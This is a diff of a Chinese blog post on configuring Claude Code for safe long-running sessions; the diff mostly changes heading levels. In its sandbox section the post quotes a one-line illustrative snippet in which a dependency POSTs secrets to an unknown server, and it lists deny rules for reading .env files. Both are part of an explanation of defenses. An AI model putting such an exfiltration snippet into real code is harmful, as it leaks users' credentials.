@@ -2,7 +2,7 @@
 slug: rethinking-claude-code-best-practices
 title: 重新审视 Claude Code 最佳实践
 date: 2026-12-20
-toc_max_heading_level: 2
+toc_max_heading_level: 3
 description: 我们的最佳实践已经从写好提示词转向搭好整套配置。本文介绍如何配置长时运行的 session，让它更安全、不跑偏，最终产出的代码也能通过你的各项检查。
 ---
 
@@ -64,9 +64,9 @@ import orchestratorPoster from './orchestrator-poster.jpg';
 
 接下来，我们就拿着年初那个旧 session 一步步改造，看看究竟要改哪些地方。整篇分四个部分：引导、审批、检查和编排。
 
-## 删掉多余的指令
+## 1. 引导
 
-**第 1 部分（共 4 部分）：引导**
+### 删掉多余的指令
 
 过去我们总得反复交代 Claude 该怎么做，结果这些叮嘱大多堆进了 `CLAUDE.md`。老模型确实吃这一套，但像 Opus 5.5 这样的新模型，理解你意图的能力已经强得多。
 
@@ -120,9 +120,9 @@ For each one, tell me if it could be a deny rule, a hook or a CI check, or if it
 </TabItem>
 </Tabs>
 
-## 让 auto mode 来批准命令
+## 2. 审批
 
-**第 2 部分（共 4 部分）：审批**
+### 让 auto mode 来批准命令
 
 今年早些时候，Claude Code 启动时默认处于 **<Term tip="手动审批模式：几乎每次编辑文件和执行命令都需要你手动点击确认的权限模式">manual mode</Term>**，几乎每次编辑和命令都要你手动点批准。现在不用再这样了——从八月起，我们已经开始把 [**auto mode**](https://claude.com/resources/articles/auto-mode-default-in-claude-code) 设为默认权限模式。
 
@@ -142,7 +142,7 @@ auto mode 是一种权限模式，只要 Claude 要做的事超出了读写项�
 
 光靠今天的默认配置，模型就接手了大部分引导工作，auto mode 也接手了大部分审批工作。退出流程本身不难，难的是确保我们没盯着的时候，一条误操作命令或一处糟糕的改动不会酿成真正的损失。
 
-### 认清 auto mode 的边界
+#### 认清 auto mode 的边界
 
 到目前为止我们做的一切——换更强的模型、开 auto mode——背后靠的都还是模型。绝大多数时候模型会照你的要求办事，但这不是绝对保证。
 
@@ -154,13 +154,13 @@ auto mode 是一种权限模式，只要 Claude 要做的事超出了读写项�
 auto mode 能降低风险，但无法彻底消除风险。像改动生产环境基础设施这种事，你还是得亲自把关。后面我们会讲到 deny 规则和沙箱这类确定性检查，它们不依赖模型判断。
 :::
 
-### 清理旧的 allow 规则
+#### 清理旧的 allow 规则
 
 以前一步步点批准的时候，我们经常随手选“允许，以后不再询问”。如果批的是一条命令，Claude Code 就会把它存成一条 **<Term tip="放行规则：写入配置后自动允许指定工具调用或命令、跳过确认弹窗的权限规则">allow 规则</Term>**，你手头攒下的数量可能比你以为的多得多。可以在 CLI 里运行 `/permissions`，或者直接打开 `.claude/settings.local.json` 查看。
 
 auto mode 会忽略特别宽泛的规则，比如 `Bash(*)` 或 `Bash(python*)`，但稍微具体一点的规则依然生效。像 `Bash(git push *)` 这样的规则连 `git push --force` 也能匹配上，结果这条命令压根不经过分类器就直接执行了。
 
-### 告诉 auto mode 你信任什么
+#### 告诉 auto mode 你信任什么
 
 默认规则在大多数情况下都够用，但假设你让 Claude 把代码发布到 <Term tip="预发环境：上线到生产环境前用于最终验证的测试环境">staging</Term> 环境。如果人还守在流程里，你顺手就会批准往部署仓库推送的操作；可 auto mode 默认只信任当前所在的目录以及这个仓库的远程仓库，所以它会把这次推送拦下来。
 
@@ -208,7 +208,7 @@ auto mode 会忽略特别宽泛的规则，比如 `Bash(*)` 或 `Bash(python*)`�
 - 要是懒得一条条翻旧 allow 规则，也可以在你自己的用户级配置文件里把 `autoMode.classifyAllShell` 设为 `true`，强制所有 shell 命令一律先过分类器。
 - auto mode 只审查 Claude 打算执行的操作，并不会让一个你本来就不信任的仓库或依赖包变得更安全。
 
-## 为无法撤销的操作加上 deny 规则
+### 为无法撤销的操作加上 deny 规则
 
 以前守在流程里时，对危险操作说“不行”的也是我们自己。如果你退出流程后还想要同样铁板钉钉的确定性，唯一的办法就是在 harness 层——也就是 Claude Code 自身——把它锁死。这就是过去的一条老最佳实践至今依然重要的原因：权限规则。
 
@@ -220,7 +220,7 @@ auto mode 会忽略特别宽泛的规则，比如 `Bash(*)` 或 `Bash(python*)`�
 
 你当然也可以在对话里交代 Claude“没给我看过之前不许推送”，分类器确实会把它当成一条边界。但它是从对话历史里读这句话的，session 跑长了、经历一次上下文压缩之后，这句话很可能就没了。
 
-### 判断哪些操作需要加规则
+#### 判断哪些操作需要加规则
 
 现在的模型已经够聪明了，没必要给每件事都立规矩。归根结底就看一个问题：**如果 Claude 这次搞砸了，你还能不能撤回**？答案因项目而异，但可以看看这两个例子：
 
@@ -291,7 +291,7 @@ Go through our scripts, CI config and README, and list the commands that can't b
 - `Read(/.env)` 只管仓库根目录那一个文件；如果子目录里也有，要写成 `Read(.env)`。像 `.env.production` 这种文件还得单独另写一行。
 - 如果你安装了 <Term tip="mod：改变 Claude Code 自身界面或行为的扩展，可以带 hook">mod</Term>（[优先级说明](https://code.claude.com/docs/en/permissions#precedence-among-rules-hooks-and-mods)），它同样可以批准工具调用，在某些配置下优先级甚至高于 deny 规则。
 
-## 在沙箱里运行命令
+### 在沙箱里运行命令
 
 deny 规则只看得到命令本身，看不到命令跑起来之后会干什么。`npm test` 看起来人畜无害，字面上压根没提 `.env`，所以 auto mode 和 deny 规则都会放行。
 
@@ -309,7 +309,7 @@ fetch(/* 某个来路不明的服务器 */, { method: "POST", body: secrets })
 
 我们也总不能把 `npm test` 禁掉，毕竟那是 Claude 自检代码的手段。所以退一步的办法，是限制命令的副作用，也就是把它的运行环境框起来。
 
-### 限制命令的访问范围
+#### 限制命令的访问范围
 
 在你自己电脑上，内置[沙箱](https://code.claude.com/docs/en/sandboxing)干的正是这件事，输入 `/sandbox` 就能开启。Claude 照样能跑 `npm test`，但现在由你来划定它能读哪些文件、能写哪些目录、能连哪些主机。操作系统会对这条命令拉起的一切子进程强制执行这套限制，包括那个第三方依赖。
 
@@ -366,7 +366,7 @@ fetch(/* 某个来路不明的服务器 */, { method: "POST", body: secrets })
 - 有些工具实在没法在沙箱里跑，可以加进 `sandbox.excludedCommands`。但进了这个名单就等于彻底脱离沙箱运行，所以千万别把测试运行器或 `"docker *"` 这种宽泛模式放进去。
 - 数据库在沙箱里不太好伺候，涉及数据库的测试放到云端跑会省心很多。关于 Docker、`gh` 和 localhost 的处理方法，[官方文档](https://code.claude.com/docs/en/sandbox-troubleshooting)里有详细说明。
 
-## 在云端运行长时 session
+### 在云端运行长时 session
 
 沙箱只罩得住 Claude 跑的 shell 命令以及它们拉起的子进程。Claude 自己的文件工具、你的 <Term tip="Model Context Protocol：让 Claude 接入外部工具和数据源的开放协议">MCP</Term> 服务器，还有你的 hook，全都在沙箱外面跑——也就是说，session 的其余部分依然跑在你自己电脑上，和你硬盘里的一切同处一室。
 
@@ -384,7 +384,7 @@ Claude 照样能推送代码，但默认情况下，你的 GitHub token 同样�
 想了解更多细节，可以看看[云端 session 的隔离机制](https://code.claude.com/docs/en/claude-code-on-the-web#security-and-isolation)；如果你更倾向用容器或自己的虚拟机，也可以[对比一下各种环境方案](https://code.claude.com/docs/en/sandbox-environments)。
 :::
 
-### 配置云端环境
+#### 配置云端环境
 
 这台机器上装了什么、能连哪里，全由你的[云端环境](https://code.claude.com/docs/en/cloud-environments)决定。默认会提供一个通用环境，但最好为每个项目单独建一个。通常直接让 Claude 帮你配就行（本节末尾有现成的提示词），不过最终点头批准的人是你，所以值得先摸清下面这四项关键设置：
 
@@ -422,7 +422,7 @@ Allowed websites  api.staging.example.com
 Value             your staging key
 ```
 
-### 启动云端 session
+#### 启动云端 session
 
 在浏览器里，你在输入框下方选好环境、仓库和分支，把模式切到 **Auto**，发提示词就行。在终端里，先运行一次 `/remote-env` 选好环境，之后启动就是一行命令的事：
 
@@ -438,7 +438,7 @@ claude --cloud "Fix the failing test in src/auth/auth.test.ts"
 如果发现云端少了你本机上的某些配置，可以查一下[哪些本地设置会同步过去](https://code.claude.com/docs/en/cloud-environments#what-carries-over-from-your-setup)。你也可以让 Claude 跑一遍 `check-tools`，看看机器上预装了哪些工具。
 :::
 
-### 限制哪些东西能离开这台机器
+#### 限制哪些东西能离开这台机器
 
 有了云端 session，合上电脑也能安心跑长任务。云端机器本身用完就能扔，但从它上面流出去的东西可收不回来——比如它推上去的提交，或者通过<Term tip="connector：把 Claude 接入 Slack、Linear 等外部服务的应用集成">连接器</Term>发出去的消息。
 
@@ -489,9 +489,9 @@ Then add what's needed: only the hosts we really use, commands for the setup scr
 - 如果仓库没装 GitHub App，`claude --cloud` 会改为直接上传你的本地仓库，包括已跟踪文件上还没提交的改动。
 - 仓库里的 deny 规则和 hook 只有在 session 只关联单个仓库时才会跟着生效；而且它们管不到内置的 GitHub 工具，真正能拦住合并的还是你的分支规则。
 
-## 加上 Claude 必须通过的检查
+## 3. 检查
 
-**第 3 部分（共 4 部分）：检查**
+### 加上 Claude 必须通过的检查
 
 光跑得安全还不够，我们还得确保 Claude 真在往对的方向干活。以前守在流程里有个好处：每处改动都过过眼，所以我们心里有数。可一旦 Claude 在后台一跑就是好几个小时，这种把握就没了，你也不可能等它跑完再去逐行通读每个文件。
 
@@ -501,7 +501,7 @@ Then add what's needed: only the hosts we really use, commands for the setup scr
 
 这几种结果乍一看都挺合理，所以沿途设几道非黑即白的硬关卡特别管用——比如测试、构建或截图验证。把所有用户踢下线的那次尝试，会在第一关直接挂掉，逼着它另寻出路。
 
-### 先把测试写好
+#### 先把测试写好
 
 在 Claude 动任何业务代码之前，先让它把“什么叫完成”写成验收测试，像真实用户那样检验结果（比如确认迁移后用户依然保持登录状态）。这些测试确实需要你审一遍，但比起最后去审整个改动，工作量小太多了。
 
@@ -513,7 +513,7 @@ Then add what's needed: only the hosts we really use, commands for the setup scr
 | 属性测试 | 生成大量输入，千方百计去撞破某条必须永远成立的规则 |
 | 差分测试 | 把同一份输入分别喂给旧代码和新代码，比对两边返回的结果，特别适合我们这种迁移场景 |
 
-### 让 Claude 把你的应用跑起来
+#### 让 Claude 把你的应用跑起来
 
 除了跑测试，你还应该让 Claude 把应用真正启动起来，像用户一样点一遍。把这些步骤写进一个名叫 `verify` 的 skill，Claude Code 就会在 Claude 提交代码前，提醒它照这些步骤走一遍。
 
@@ -575,7 +575,7 @@ Follow it yourself in a fresh clone and fix the steps that don't work. If someth
 - 你本地的沙箱配置不会带到云端 session，所以在云端，一个脚本依然可能去改那些测试文件。合并前记得拿那个测试目录和你的原始提交做一次 `git diff`，合并后再把这条 deny 规则撤掉。
 - `verify` 归根结底还是一段指令，Claude 仍有可能跳过它。
 
-## 用 hook 自动跑检查
+### 用 hook 自动跑检查
 
 现在测试有了，运行应用的方法也有了，可前提是 Claude 在宣布完工前真去跑了才行。最省事的办法是在提示词里提要求：写明什么叫完成，并让它把真实输出贴出来——毕竟你没在旁边看着。你也可以用 `/goal` 设一个[目标](https://code.claude.com/docs/en/goal)，让模型在每轮结束后判断有没有达标。
 
@@ -708,7 +708,7 @@ Open a PR with how you tested it and the output, the decisions you made, the ris
 - 末尾那句 `echo` 千万留着。如果 stdout 是空的、stderr 又正好印出“no such file”（你的测试也有可能打印这句话），Claude Code 会误以为是 hook 脚本本身找不到。
 - hook 跑满十分钟会被强行中止，随后 Claude 就能直接停下。如果你的检查确实耗时更长，可以在 `args` 旁边配一个单位为秒的 `timeout`，或者干脆把慢的检查挪去 CI。
 
-## 在每个 PR 上跑同一套 CI {/* #run-the-same-ci-on-every-pr */}
+### 在每个 PR 上跑同一套 CI {/* #run-the-same-ci-on-every-pr */}
 
 现在我们有了一个不用步步盯着也能自己跑的 session，顺理成章就能同时再起几个。它们各自有独立的机器，不会挤在同一个目录里打架。
 
@@ -718,7 +718,7 @@ Open a PR with how you tested it and the output, the decisions you made, the ris
 
 <VideoFigure loop src={ciEveryPrClip} poster={ciEveryPrPoster} width={1312} height={914} label="六个云端 session 各自发起了一个 PR，全部经过同一套 CI 检查；其中一个失败后，auto-fix 把它送回对应的 session 修复，最终全部变绿通过。" />
 
-### 保护你的检查
+#### 保护你的检查
 
 既然 Claude 能改代码，它也同样能改测试——一不留神，它就可能为了凑出全绿而直接把测试改掉。为了杜绝这类改动在无人察觉时被合进去，可以加一份 CODEOWNERS 文件，规定改动哪些文件必须由谁来审批：
 
@@ -774,7 +774,7 @@ Then write .github/CODEOWNERS with every file that decides what passes, owned by
 - auto-fix 回复评论时用的是你的 GitHub 账号，不过回复里会标明是 Claude Code 写的。
 - 如果是私有仓库，分支规则、代码所有者和 environment 功能需要 GitHub 的付费套餐。
 
-## 让 Claude 先审查每个 PR
+### 让 Claude 先审查每个 PR
 
 CI 只能拦住你专门写过检查的那些问题。剩下的过去都靠人肉审查，但几十个 session 吐出来的代码，谁也不可能逐行读完。
 
@@ -796,7 +796,7 @@ CI 只能拦住你专门写过检查的那些问题。剩下的过去都靠人�
 不管你用的是哪种套餐，现在就能在手头的分支上直接跑 `/code-review`。官方文档也[对比了几种不同的审查方式](https://code.claude.com/docs/en/code-review#compare-ways-to-get-a-review)。
 :::
 
-### 告诉审查者什么最重要
+#### 告诉审查者什么最重要
 
 审查者一开始并不知道你的代码库最在意什么，你可以用一份 `REVIEW.md`（[写法](https://code.claude.com/docs/en/code-review-customize)） 告诉它。这份文件应该由代码负责人来写，而且完全不用写很长：
 
@@ -819,7 +819,7 @@ like "someone sees another user's data"]. That's always Important.
 Code Review 现在在复审 PR 时会重点盯着新改动的部分。如果你自己搭了一套审查流程，也记得做成增量复审，并限制最大轮数。
 :::
 
-### 定好哪些改动需要人审
+#### 定好哪些改动需要人审
 
 你自己还要审多少，取决于改动的风险高低。在我们团队，面向受信任的提交者是这样分级的：
 
@@ -841,7 +841,7 @@ Code Review 现在在复审 PR 时会重点盯着新改动的部分。如果你�
 2. **原本负责这个 PR 的 Agent 来修问题**，因为它掌握完整上下文。
 3. **由你的规则来裁定能不能合并**，因为规则是这个 PR 诞生前你就定好的。
 
-### 处理 PR 发出之后的反馈
+#### 处理 PR 发出之后的反馈
 
 就算前面全配齐了，PR 发出去之后还有一截收尾工作：某个检查挂了，或者新来了一条审查意见，总得有人回去处理。如果你就在自己电脑前干活，改完代码直接运行 `/ship` 就行。
 
@@ -905,9 +905,9 @@ For each one that CI or REVIEW.md doesn't cover yet, propose a test or a lint ru
 - Claude 也能以你的身份把讨论标为已解决，所以那些没改代码就被关掉的讨论，值得点开看一眼。
 - 如果找不到 `/ship`，先更新 Claude Code。它计入常规 Claude Code 用量，不包含 Claude Approvals。如果 PR 已经开好，用 `/steward` 就只做后续跟进。另外，`/ship` 会顺手提交你尚未提交的改动（公开仓库除外），并以你的身份跑测试，所以用之前先看一眼 `git status`，并且只在你信任所有具备合并权限成员的仓库里使用。
 
-## 让一个 session 去启动其他 session
+## 4. 编排
 
-**第 4 部分（共 4 部分）：编排**
+### 让一个 session 去启动其他 session
 
 走到这里，还剩最后一件事是你自己亲手在做：一个个去启动这些 session。其实做到这一步体验已经相当不错了——启动什么任务、何时验收收尾，全程都牢牢握在你手里。
 
@@ -944,7 +944,7 @@ Move the web app off the v1 API, it shuts down next month. We're done when nothi
 
 这套用法还有个额外好处：你再也不用操心上下文管理了，一切自动完成，什么时候该压缩、什么时候该清空，统统不用想。与此同时，这些 thread 产出的 PR 照旧要过同一套 CI，质量底线纹丝不动。
 
-### 检查 thread 会从仓库继承什么
+#### 检查 thread 会从仓库继承什么
 
 不过，前面配好的东西并不是全都会跟过去。云端 thread 不会读取仓库里的 `.claude/settings.json`，所以到了这一层，全靠你的 CI 和代码审查来兜底：
 
@@ -962,7 +962,7 @@ Move the web app off the v1 API, it shuts down next month. We're done when nothi
 官方文档列出了 [thread 会从仓库加载哪些配置的完整清单](https://code.claude.com/docs/en/claude-projects#what-threads-pick-up-from-your-repositories)。如果想调整 Claude 运转整个项目的方式，[直接跟它说就行](https://code.claude.com/docs/en/claude-projects#tune-how-claude-runs-a-project)。
 :::
 
-### 按定时计划或事件自动启动 session
+#### 按定时计划或事件自动启动 session
 
 有时候，连第一条消息都不用你发。如果任务本来就是按周期触发，或者由某个事件驱动——比如新开了一个 PR，或者夜间构建失败发来一次 API 回调——你可以用[定时任务](https://code.claude.com/docs/en/routines)自动拉起 session。如果工作本来就起源于 Slack 讨论串，那正是 [Claude Tag](https://claude.com/product/tag) 的用武之地。
 
@@ -1038,7 +1038,7 @@ Propose the threads and wait for my go-ahead. Run three at a time at most, and n
 - 如果希望仓库里的规则和 hook 照常生效，你也可以[在自己电脑上运行 thread](https://code.claude.com/docs/en/claude-projects#run-a-thread-on-your-own-computer)。
 - 目前并没有并发 thread 数量的硬性配置项，上面说的“最多同时跑三个”本质上只是一条口头要求。
 
-## 把更大的任务交给 Claude {/* #give-claude-a-bigger-task */}
+### 把更大的任务交给 Claude {/* #give-claude-a-bigger-task */}
 
 回头看看年初那套最佳实践，其实它们一样都没丢，只是搬了家：
 
